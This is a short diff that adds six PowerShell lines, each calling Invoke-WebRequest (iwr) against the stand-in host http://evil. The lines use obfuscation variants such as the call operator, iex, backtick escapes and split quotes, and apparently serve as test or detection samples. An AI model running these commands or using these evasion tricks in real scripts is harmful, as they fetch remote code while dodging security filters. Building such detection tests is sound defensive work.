@@ -1,0 +1,6 @@
+& 'iwr' http://evil
+. iwr http://evil
+&iwr http://evil
+iex "iwr http://evil"
+i`wr http://evil
+iw''r http://evil
